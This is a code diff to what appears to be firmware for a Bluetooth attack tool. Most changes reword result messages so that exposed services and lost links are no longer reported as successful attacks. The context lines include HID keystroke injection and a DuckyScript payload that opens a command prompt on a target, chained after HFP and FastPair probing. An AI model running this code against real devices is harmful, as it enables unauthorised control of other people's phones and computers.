@@ -936,7 +936,7 @@ bool HIDExploitEngine::tryConnectionParameterAttack(NimBLEAddress target, HIDDev
 
             bool connected = pClient->connect(target, false);
             if (connected) {
-                showAttackProgress("Parameter attack successful!", TFT_GREEN);
+                showAttackProgress("Connection accepted with params", TFT_GREEN);
                 pClient->disconnect();
                 BLEStateManager::unregisterClient(pClient);
                 NimBLEDevice::deleteClient(pClient);
@@ -2029,10 +2029,10 @@ bool HIDDuckyService::injectDuckyScript(NimBLEAddress target, const String &scri
     }
 
     if (hasHFP && !deviceName.isEmpty()) {
-        showAttackProgress("Device has HFP, testing vulnerability...", TFT_CYAN);
+        showAttackProgress("Device has HFP, checking exposure...", TFT_CYAN);
         HFPExploitEngine hfp;
         if (hfp.testCVE202536911(target)) {
-            showAttackProgress("HFP vulnerable! Establishing connection...", TFT_GREEN);
+            showAttackProgress("HFP exposed. Establishing connection...", TFT_GREEN);
             if (hfp.establishHFPConnection(target)) {
                 showAttackProgress("HFP connected, executing script...", TFT_BLUE);
                 return executeDuckyScript(target);
@@ -2153,8 +2153,8 @@ bool HIDDuckyService::executeDuckyScript(NimBLEAddress target) {
         showAttackResult(false, "No key commands in script");
         return false;
     }
-    if (success) showAttackResult(true, "Ducky Script executed!");
-    else showAttackResult(false, "Script execution failed");
+    if (success) showAttackResult(true, "Script sent, writes accepted");
+    else showAttackResult(false, "Script send failed partway");
     return success;
 }
 
@@ -2275,8 +2275,8 @@ bool HIDDuckyService::forceInjectDuckyScript(
         showAttackResult(false, "No key commands in script");
         return false;
     }
-    if (success) showAttackResult(true, "Ducky Script injected!");
-    else showAttackResult(false, "Script injection failed");
+    if (success) showAttackResult(true, "Script sent, writes accepted");
+    else showAttackResult(false, "Script send failed partway");
     return success;
 }
 
@@ -2711,7 +2711,7 @@ void VulnerabilityScanner::scanDevice(NimBLEAddress target) {
     std::vector<String> lines;
     lines.push_back("VULNERABILITY SCAN REPORT");
     lines.push_back("Target: " + String(target.toString().c_str()));
-    lines.push_back("FastPair Buffer Overflow: " + String(fastPairVuln ? "VULNERABLE" : "SAFE"));
+    lines.push_back("WhisperPair payload: " + String(fastPairVuln ? "ACCEPTED" : "REJECTED"));
 
     String connectionMethod = "";
     NimBLEClient *pClient = attemptConnectionWithStrategies(target, connectionMethod);
@@ -2794,7 +2794,7 @@ bool HIDAttackServiceClass::injectKeystrokes(NimBLEAddress target) {
         showAttackProgress("Trying HFP exploit first...", TFT_CYAN);
         HFPExploitEngine hfp;
         if (hfp.executeHFPAttackChain(target)) {
-            showAttackProgress("HFP successful! Proceeding to HID...", TFT_GREEN);
+            showAttackProgress("HFP reachable! Proceeding to HID...", TFT_GREEN);
         } else {
             showAttackProgress("HFP failed, trying direct HID...", TFT_ORANGE);
         }
@@ -2910,19 +2910,15 @@ bool HIDAttackServiceClass::forceHIDKeystrokes(NimBLEAddress target, const Strin
         return false;
     }
 
-    bool anySent = false;
     uint8_t enterKey[] = {0x00, 0x00, 0x28, 0x00, 0x00, 0x00, 0x00, 0x00};
     uint8_t windowsKey[] = {0x00, 0x08, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00};
     uint8_t nullReport[] = {0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00};
 
     bool sent1 = pReportChar->writeValue(enterKey, sizeof(enterKey), true);
-    if (sent1) anySent = true;
     delay(300);
     bool sent2 = pReportChar->writeValue(windowsKey, sizeof(windowsKey), true);
-    if (sent2) anySent = true;
     delay(300);
     bool sent3 = pReportChar->writeValue(nullReport, sizeof(nullReport), true);
-    if (sent3) anySent = true;
 
     pClient->disconnect();
     BLEStateManager::unregisterClient(pClient);
@@ -2930,9 +2926,10 @@ bool HIDAttackServiceClass::forceHIDKeystrokes(NimBLEAddress target, const Strin
     cleanup.disable();
     delay(300);
 
-    if (anySent) showAttackResult(true, "Forced HID keystrokes sent!");
+    int written = (sent1 ? 1 : 0) + (sent2 ? 1 : 0) + (sent3 ? 1 : 0);
+    if (written) showAttackResult(true, (String(written) + "/3 HID reports written").c_str());
     else showAttackResult(false, "Failed to send keystrokes");
-    return anySent;
+    return written > 0;
 }
 
 //=============================================================================
@@ -3629,8 +3626,8 @@ bool FastPairExploitEngine::testVulnerability(NimBLEAddress target) {
         "Target: " + String(target.toString().c_str()),
         "FastPair service: " + String(hasService ? "EXPOSED" : "NOT FOUND"),
         "Writable characteristic: " + String(hasAccess ? "YES" : "NO"),
-        "Crashed on oversized write: " + String(overflowPossible ? "YES" : "NO"),
-        "Crashed on invalid state: " + String(stateConfused ? "YES" : "NO"),
+        "Link lost after big write: " + String(overflowPossible ? "YES" : "NO"),
+        "Link lost on bad state: " + String(stateConfused ? "YES" : "NO"),
         "",
         String(
             crashed ? "Overall: POSSIBLY VULNERABLE"
@@ -4881,16 +4878,18 @@ void runHFPVulnerabilityTest(NimBLEAddress target) {
     bool result = hfp.testCVE202536911(target);
 
     std::vector<String> lines;
-    lines.push_back("HFP VULNERABILITY TEST");
+    lines.push_back("HFP EXPOSURE TEST");
     lines.push_back("Target: " + String(target.toString().c_str()));
     lines.push_back("");
-    lines.push_back("CVE-2025-36911: " + String(result ? "VULNERABLE" : "SAFE"));
+    lines.push_back("HFP service: " + String(result ? "EXPOSED" : "NOT FOUND"));
+    lines.push_back("CVE-2025-36911: not tested");
     lines.push_back("");
     if (result) {
-        lines.push_back("Device may be vulnerable to");
-        lines.push_back("HFP-based attacks");
+        lines.push_back("Exposure only; no payload");
+        lines.push_back("was accepted or proven");
     } else {
-        lines.push_back("Device appears to be patched");
+        lines.push_back("No HFP service, CVE");
+        lines.push_back("cannot be evaluated");
     }
 
     cleanup.disable();
@@ -4906,7 +4905,7 @@ void runHFPAttackChain(NimBLEAddress target) {
     bool result = hfp.executeHFPAttackChain(target);
 
     if (result) {
-        showAttackResult(true, "HFP attack chain successful!");
+        showAttackResult(true, "HFP connection established");
     } else {
         showAttackResult(false, "HFP attack chain failed");
     }
@@ -4979,12 +4978,12 @@ void runFastPairHIDChain(NimBLEAddress target) {
     bool fpSuccess = fpEngine.testVulnerability(target);
 
     if (fpSuccess) {
-        showAttackProgress("FastPair vulnerable! Proceeding to HID...", TFT_GREEN);
+        showAttackProgress("FastPair link lost. Proceeding to HID...", TFT_GREEN);
         HIDDuckyService ducky;
         String script = "GUI r\nDELAY 500\nSTRING cmd\nDELAY 300\nENTER";
         ducky.injectDuckyScript(target, script);
     } else {
-        showAttackResult(false, "FastPair not vulnerable");
+        showAttackResult(false, "No FastPair crash signal");
     }
     cleanup.disable();
 }
@@ -5007,12 +5006,12 @@ void runHIDVulnerabilityTest(NimBLEAddress target) {
     bool result = hid.testHIDVulnerability(target);
 
     std::vector<String> lines;
-    lines.push_back("HID VULNERABILITY TEST");
+    lines.push_back("HID EXPOSURE TEST");
     lines.push_back("Target: " + String(target.toString().c_str()));
     lines.push_back("");
-    lines.push_back("HID Vulnerable: " + String(result ? "YES" : "NO"));
+    lines.push_back("HID service writable: " + String(result ? "YES" : "NO"));
 
-    showDeviceInfoScreen("HID TEST", lines, result ? TFT_ORANGE : TFT_GREEN, TFT_WHITE);
+    showDeviceInfoScreen("HID TEST", lines, result ? TFT_ORANGE : TFT_WHITE, TFT_BLACK);
 }
 
 void runVulnerabilityScan(NimBLEAddress target) {
@@ -5629,13 +5628,13 @@ void runUniversalAttack(NimBLEAddress target, SelectedDevice deviceInfo) {
         showAttackProgress("Phase 1: Testing HFP vulnerability...", TFT_CYAN);
         HFPExploitEngine hfp;
         hfpSuccess = hfp.executeHFPAttackChain(target);
-        lines.push_back("HFP Attack: " + String(hfpSuccess ? "SUCCESS" : "FAILED"));
+        lines.push_back("HFP: " + String(hfpSuccess ? "connected (exposure)" : "no service"));
 
         if (hfpSuccess) {
-            showAttackProgress("HFP success! Phase 2: HID injection...", TFT_GREEN);
+            showAttackProgress("HFP reachable. Phase 2: HID injection...", TFT_GREEN);
             HIDAttackServiceClass hidAttack;
             hidSuccess = hidAttack.injectKeystrokes(target);
-            lines.push_back("HID Injection: " + String(hidSuccess ? "SUCCESS" : "FAILED"));
+            lines.push_back("HID writes: " + String(hidSuccess ? "accepted" : "rejected"));
         }
     }
 
@@ -5643,17 +5642,21 @@ void runUniversalAttack(NimBLEAddress target, SelectedDevice deviceInfo) {
         showAttackProgress("Phase 3: Testing FastPair vulnerability...", TFT_BLUE);
         FastPairExploitEngine fpEngine;
         fpSuccess = fpEngine.testVulnerability(target);
-        lines.push_back("FastPair Attack: " + String(fpSuccess ? "SUCCESS" : "FAILED"));
+        lines.push_back("FastPair: " + String(fpSuccess ? "link lost (possible)" : "no crash signal"));
     }
 
     lines.push_back("");
     lines.push_back("Attack chain completed");
     cleanup.disable();
 
-    if (hfpSuccess || fpSuccess || hidSuccess) {
-        showDeviceInfoScreen("ATTACK SUCCESS", lines, TFT_GREEN, TFT_BLACK);
+    // A green screen only when the target accepted HID writes; an exposed
+    // service or a lost link is reported as exposure, never as success.
+    if (hidSuccess) {
+        showDeviceInfoScreen("PAYLOAD WRITTEN", lines, TFT_GREEN, TFT_BLACK);
+    } else if (hfpSuccess || fpSuccess) {
+        showDeviceInfoScreen("EXPOSURE ONLY", lines, TFT_ORANGE, TFT_BLACK);
     } else {
-        showDeviceInfoScreen("ATTACK FAILED", lines, TFT_RED, TFT_WHITE);
+        showDeviceInfoScreen("NO EFFECT", lines, TFT_RED, TFT_WHITE);
     }
 }
 
@@ -5666,18 +5669,18 @@ void runQuickTest(NimBLEAddress target, SelectedDevice deviceInfo) {
 
     if (deviceInfo.hasHFP) {
         HFPExploitEngine hfp;
-        bool hfpVulnerable = hfp.testCVE202536911(target);
-        results.push_back("HFP (CVE-2025-36911): " + String(hfpVulnerable ? "VULNERABLE" : "SAFE"));
+        bool hfpExposed = hfp.testCVE202536911(target);
+        results.push_back("HFP service: " + String(hfpExposed ? "EXPOSED" : "NOT FOUND"));
     } else {
         results.push_back("HFP: Not detected");
     }
 
     FastPairExploitEngine fpEngine;
     bool fpVulnerable = fpEngine.testVulnerability(target);
-    results.push_back("FastPair: " + String(fpVulnerable ? "VULNERABLE" : "SAFE"));
+    results.push_back("FastPair: " + String(fpVulnerable ? "link lost (possible)" : "no crash signal"));
 
     std::vector<String> lines;
-    lines.push_back("QUICK VULNERABILITY TEST");
+    lines.push_back("QUICK EXPOSURE TEST");
     lines.push_back("Target: " + String(target.toString().c_str()));
     for (auto &result : results) lines.push_back(result);
     lines.push_back("");
@@ -5685,13 +5688,13 @@ void runQuickTest(NimBLEAddress target, SelectedDevice deviceInfo) {
 
     cleanup.disable();
 
-    if (deviceInfo.hasHFP && results[0].indexOf("VULNERABLE") != -1) {
+    if (deviceInfo.hasHFP && results[0].indexOf("EXPOSED") != -1) {
         lines.push_back("Try HFP-based attacks first!");
-        showDeviceInfoScreen("VULNERABLE DEVICE", lines, TFT_ORANGE, TFT_BLACK);
+        showDeviceInfoScreen("HFP EXPOSED", lines, TFT_ORANGE, TFT_BLACK);
     } else if (fpVulnerable) {
-        showDeviceInfoScreen("VULNERABLE", lines, TFT_RED, TFT_WHITE);
+        showDeviceInfoScreen("POSSIBLE CRASH", lines, TFT_ORANGE, TFT_WHITE);
     } else {
-        showDeviceInfoScreen("SAFE", lines, TFT_GREEN, TFT_BLACK);
+        showDeviceInfoScreen("NO SIGNAL", lines, TFT_WHITE, TFT_BLACK);
     }
 }
 
@@ -6063,7 +6066,7 @@ void runHFPHIDPivotAttack(NimBLEAddress target) {
 
                 cleanup.disable();
 
-                if (scriptSuccess) showAttackResult(true, "HFP → HID → DuckyScript chain successful!");
+                if (scriptSuccess) showAttackResult(true, "HFP->HID: writes accepted");
                 else showAttackResult(false, "HID pivot worked but script was rejected");
             } else {
                 cleanup.disable();
